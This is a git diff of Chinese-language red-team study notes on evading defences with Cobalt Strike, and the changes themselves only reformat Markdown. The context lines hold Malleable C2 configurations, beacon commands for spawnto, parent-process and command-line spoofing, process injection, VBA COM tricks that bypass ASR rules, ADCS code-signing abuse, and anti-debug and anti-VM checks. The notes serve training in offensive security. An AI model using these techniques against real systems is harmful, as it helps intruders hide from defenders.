@@ -62,13 +62,14 @@ Artifact Kit 包含载荷工件的源代码，用于开发沙箱安全的工件�
 四个关键配置：
 
 | 配置 | 说明 |
-| ------|------|
+| ------ | ------ |
 | `set userwx "false"` | 反射加载器将 Beacon DLL 分配为 RW/RX 而非 RWX |
 | `set cleanup "true"` | Beacon 加载后释放反射加载器内存，移除其指示器 |
 | `set module_x64 "xpsservices.dll"` | 伪装内存区域为由合法 DLL 支持 |
 | `transform-x64 { strrep ... }` | 字符串替换，移除 "beacon.x64.dll"、"ReflectiveLoader" 等 |
 
 **示例 Malleable C2 stage 块配置**:
+
 ```
 stage {
     set userwx "false";
@@ -94,6 +95,7 @@ AMSI (反恶意软件扫描接口) 被 PowerShell、VBScript、JavaScript、VBA 
 ### 行为检测对抗
 
 **Spawnto 更改**:
+
 ```
 beacon> spawnto x64 %windir%\sysnative\dllhost.exe
 beacon> spawnto x86 %windir%\syswow64\dllhost.exe
@@ -104,6 +106,7 @@ beacon> spawnto x86 %windir%\syswow64\dllhost.exe
 - PsExec 横向移动时使用 `ak-settings spawnto_x64` 覆盖
 
 **PPID 欺骗**:
+
 ```
 beacon> ppid 2704    # 设置 explorer 为父进程
 ```
@@ -112,6 +115,7 @@ beacon> ppid 2704    # 设置 explorer 为父进程
 - 通过 STARTUPINFOEX + PROC_THREAD_ATTRIBUTE_PARENT_PROCESS 实现
 
 **命令行伪造**:
+
 ```
 beacon> argue C:\Windows\system32\cmd.exe /c ping 127.0.0.1 -n 10
 ```
@@ -133,6 +137,7 @@ beacon> argue C:\Windows\system32\cmd.exe /c ping 127.0.0.1 -n 10
 5. 浏览器会为每个标签页合法生成新子进程
 
 **示例 — 系统级隐藏**:
+
 ```
 beacon> inject 2796 x64 smb     # 注入到 amazon-ssm-agent.exe
 beacon> spawnto x64 %ProgramFiles%\Amazon\SSM\ssm-agent-worker.exe
@@ -157,6 +162,7 @@ beacon> spawnto x64 %ProgramFiles%\Amazon\SSM\ssm-agent-worker.exe
 - SMB Beacon: `msagent_##`
 
 **混淆**:
+
 ```
 post-ex {
     set pipename "totally_not_beacon, legitPipe_##";
@@ -292,6 +298,7 @@ FARPROC CustomGetProcAddress(HMODULE hModule, LPCSTR lpProcName) {
 ### Module 59 — Detours Library
 
 Microsoft Detours:
+
 ```c
 // 使用 Detours Hook MessageBoxW
 DetourTransactionBegin();
@@ -325,6 +332,7 @@ DetourTransactionCommit();
 ### SpawnTo / PPID 伪造 / 命令行伪造
 
 **SpawnTo 控制**:
+
 ```
 beacon> spawnto x64 %windir%\sysnative\notepad.exe
 beacon> spawnto x86 %windir%\syswow64\notepad.exe
@@ -345,7 +353,7 @@ beacon> spawnto x86 %windir%\syswow64\notepad.exe
 ### Session Prepping (会话准备)
 
 | 场景 | 策略 |
-|------|------|
+| ------ | ------ |
 | 钓鱼初始入侵 | 注入浏览器进程 (Edge/Chrome/IE) |
 | 横向移动 (PsExec) | 迁移到用户空间进程或第三方服务 |
 | SYSTEM 级别持久 | 隐藏为第三方服务子进程 |
@@ -395,7 +403,7 @@ stage {
 ASR 规则列表（重点关注的）:
 
 | GUID | 规则 |
-|------|------|
+| ------ | ------ |
 | d4f940ab-... | 阻止所有 Office 应用程序创建子进程 |
 | 9e6c4e1f-... | 阻止从 LSASS 窃取凭据 |
 | d1e49aac-... | 阻止 Office 应用程序向其他进程注入代码 |
@@ -403,6 +411,7 @@ ASR 规则列表（重点关注的）:
 | 92e97fa1-... | 阻止 Office 宏调用 Win32 API |
 
 **枚举 ASR 规则**:
+
 ```
 # GPO 枚举
 Get-DomainGPO -Name ASR -Properties GpcFileSysPath
@@ -415,6 +424,7 @@ Get-MpPreference | select -expand AttackSurfaceReductionRules_Ids
 ### 阻止子进程绕过
 
 **COM 绕过** — MMC20.Application:
+
 ```vba
 Sub Exec()
     Dim mmc As Object
@@ -425,6 +435,7 @@ End Sub
 ```
 
 **COM 绕过** — ShellWindows:
+
 ```vba
 Sub Exec()
     Dim com As Object
@@ -504,7 +515,7 @@ ConvertTo-CIPolicy -BinaryFilePath SIPolicy.p7b -XmlFilePath policy.xml
 WDAC 信任规则类型:
 
 | 类型 | 说明 |
-|------|------|
+| ------ | ------ |
 | Hash | 基于哈希值允许 |
 | FileName | 基于原始文件名允许 |
 | FilePath | 基于路径位置允许 |
@@ -534,6 +545,7 @@ WDAC 信任规则类型:
 **PCA (Private CA)**: 信任 CA 颁发的所有代码签名证书
 
 **利用 ADCS 获取签名证书**:
+
 ```
 # 生成密钥对
 keytool -genkey -alias server -keyalg RSA -keysize 2048 -keystore keystore.jks
@@ -545,6 +557,7 @@ keytool -import -trustcacerts -alias server -file certnew.p7b -keystore keystore
 ```
 
 **Malleable C2 代码签名**:
+
 ```
 code-signer {
     set keystore "keystore.jks";
@@ -579,7 +592,7 @@ code-signer {
 ### Module 71 — 反调试
 
 | 技术 | 实现 |
-|------|------|
+| ------ | ------ |
 | IsDebuggerPresent | 检查 PEB→BeingDebugged 标志 |
 | NtGlobalFlag | 检查 PEB→NtGlobalFlag (0x70 表示调试) |
 | CheckRemoteDebuggerPresent | 检查远程调试器 |
@@ -598,7 +611,7 @@ code-signer {
 ### Module 73 — 反虚拟机
 
 | 技术 | 检测目标 |
-| ------|----------|
+| ------ | ---------- |
 | 注册表检查 | HKLM\HARDWARE\DESCRIPTION\System\BIOS 中的 VM 字符串 |
 | 进程检查 | VBoxService.exe, vmtoolsd.exe, vmwaretray.exe |
 | MAC 地址 | VMware 默认 00:05:69/00:0C:29/00:50:56; VirtualBox 08:00:27 |
@@ -659,7 +672,7 @@ code-signer {
 ## 工具速查
 
 | 工具 | 用途 |
-|------|------|
+| ------ | ------ |
 | ThreatCheck | 扫描二进制/脚本中的 Defender 签名 |
 | Artifact Kit | 自定义 Cobalt Strike 工件 |
 | Resource Kit | 自定义脚本载荷模板 |
